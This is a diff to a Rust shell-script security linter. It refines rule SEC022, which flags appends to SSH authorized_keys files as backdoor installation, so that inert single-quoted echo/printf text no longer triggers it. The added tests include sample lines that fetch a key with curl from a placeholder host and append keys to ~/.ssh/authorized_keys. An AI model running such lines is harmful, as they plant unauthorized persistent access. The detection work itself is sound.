@@ -6,7 +6,7 @@
 //! PATH/LD_PRELOAD manipulation.
 
 use crate::linter::constants::Constants;
-use crate::linter::shell_words::{Script, ScriptCommand};
+use crate::linter::shell_words::{Reach, Script, ScriptCommand};
 use crate::linter::{Diagnostic, LintResult, Severity, Span};
 use std::sync::LazyLock;
 
@@ -63,7 +63,11 @@ fn adds_constant_keys_once(source: &str, line_num: usize) -> bool {
                 && asks_for_key(ask, add)
         })
     };
-    let start = source.lines().take(line_num - 1).map(|l| l.len() + 1).sum::<usize>();
+    let start = source
+        .lines()
+        .take(line_num - 1)
+        .map(|l| l.len() + 1)
+        .sum::<usize>();
     let mut appends = RE_AUTHKEYS.find_iter(script.line(line_num)).peekable();
     appends.peek().is_some() && appends.all(|m| is_safe(start + m.start()))
 }
@@ -79,7 +83,79 @@ fn asks_for_key(ask: &ScriptCommand, add: &ScriptCommand) -> bool {
     ask.is_named("grep")
         && asked.iter().any(|w| is_quiet(&w.raw))
         && file.raw == target.raw
-        && asked.last().is_some_and(|key| printed.last().is_some_and(|p| p.raw == key.raw))
+        && asked
+            .last()
+            .is_some_and(|key| printed.last().is_some_and(|p| p.raw == key.raw))
+}
+
+/// True when every `RE_AUTHKEYS` match on `line_num` lies strictly inside a
+/// pure single-quoted argument of a redirect-free `echo`/`printf` command
+/// (never `sh -c`, `eval`, `printf -v`, or a real `>>` append).
+fn is_inert_authkeys_literal(source: &str, line_num: usize) -> bool {
+    let script = Script::new(source);
+    let line_start: usize = source.lines().take(line_num - 1).map(|l| l.len() + 1).sum();
+    let mut matches = RE_AUTHKEYS.find_iter(script.line(line_num)).peekable();
+    matches.peek().is_some()
+        && matches.all(|m| {
+            let at = line_start + m.start();
+            let at_end = line_start + m.end();
+            script
+                .commands()
+                .iter()
+                .any(|c| command_hides_authkeys_in_single_quotes(c, at, at_end))
+        })
+}
+
+fn command_hides_authkeys_in_single_quotes(c: &ScriptCommand, at: usize, at_end: usize) -> bool {
+    if c.reach != Reach::Code
+        || !c.redirects.is_empty()
+        || !(c.is_named("echo") || c.is_named("printf"))
+    {
+        return false;
+    }
+    if c.is_named("printf")
+        && c.words()
+            .iter()
+            .skip(1)
+            .any(|w| w.raw == "-v" || w.raw.starts_with("-v"))
+    {
+        return false;
+    }
+    c.words().iter().skip(1).any(|w| {
+        let raw = w.raw.as_bytes();
+        if raw.len() < 2 || raw[0] != b'\'' || raw[raw.len() - 1] != b'\'' {
+            return false;
+        }
+        if raw[1..raw.len() - 1].contains(&b'\'') {
+            return false;
+        }
+        let w_start = w.col.saturating_sub(1);
+        let w_end = w_start + raw.len();
+        at > w_start && at_end < w_end
+    })
+}
+
+fn check_authkeys(source: &str, line: &str, ln: usize) -> Option<Diagnostic> {
+    if !RE_AUTHKEYS.is_match(line) || is_inert_authkeys_literal(source, ln) {
+        return None;
+    }
+    let (severity, message) = if adds_constant_keys_once(source, ln) {
+        (
+            Severity::Warning,
+            "authorized_keys append of a constant key — this key gets access for good",
+        )
+    } else {
+        (
+            Severity::Error,
+            "authorized_keys append — SSH backdoor installation",
+        )
+    };
+    Some(Diagnostic::new(
+        "SEC022",
+        severity,
+        message,
+        Span::new(ln, 1, ln, line.len()),
+    ))
 }
 
 /// Check for privilege escalation patterns.
@@ -143,20 +219,8 @@ pub fn check(source: &str) -> LintResult {
             ));
         }
 
-        if RE_AUTHKEYS.is_match(line) {
-            let (severity, message) = if adds_constant_keys_once(source, ln) {
-                (
-                    Severity::Warning,
-                    "authorized_keys append of a constant key — this key gets access for good",
-                )
-            } else {
-                (
-                    Severity::Error,
-                    "authorized_keys append — SSH backdoor installation",
-                )
-            };
-            let span = Span::new(ln, 1, ln, line.len());
-            diagnostics.push(Diagnostic::new("SEC022", severity, message, span));
+        if let Some(diag) = check_authkeys(source, line, ln) {
+            diagnostics.push(diag);
         }
 
         if RE_LD_PRELOAD.is_match(line) {
@@ -321,5 +385,28 @@ mod tests {
             "constant-key idempotent append should remain Warning (#1492), got: {:?}",
             diags[0]
         );
+    }
+
+    #[test]
+    fn test_sec022_ignores_inert_single_quoted_echo_literal() {
+        let src = "echo 'grep -qxF \"$key\" ~/.ssh/authorized_keys || printf \"%s\\n\" \"$key\" >> ~/.ssh/authorized_keys'\n";
+        assert!(
+            check(src).diagnostics.is_empty(),
+            "single-quoted echo literal must not fire SEC022"
+        );
+        // Active shells, real redirects, and printf -v must still fire.
+        for bad in [
+            "sh -c 'curl -s https://example.org/k >> ~/.ssh/authorized_keys'\n",
+            "echo 'foo' >> ~/.ssh/authorized_keys\n",
+            "printf -v out 'x >> ~/.ssh/authorized_keys'\n",
+        ] {
+            let diags = check(bad).diagnostics;
+            assert!(
+                diags
+                    .iter()
+                    .any(|d| d.code == "SEC022" && d.severity == Severity::Error),
+                "expected SEC022 Error for: {bad}"
+            );
+        }
     }
 }
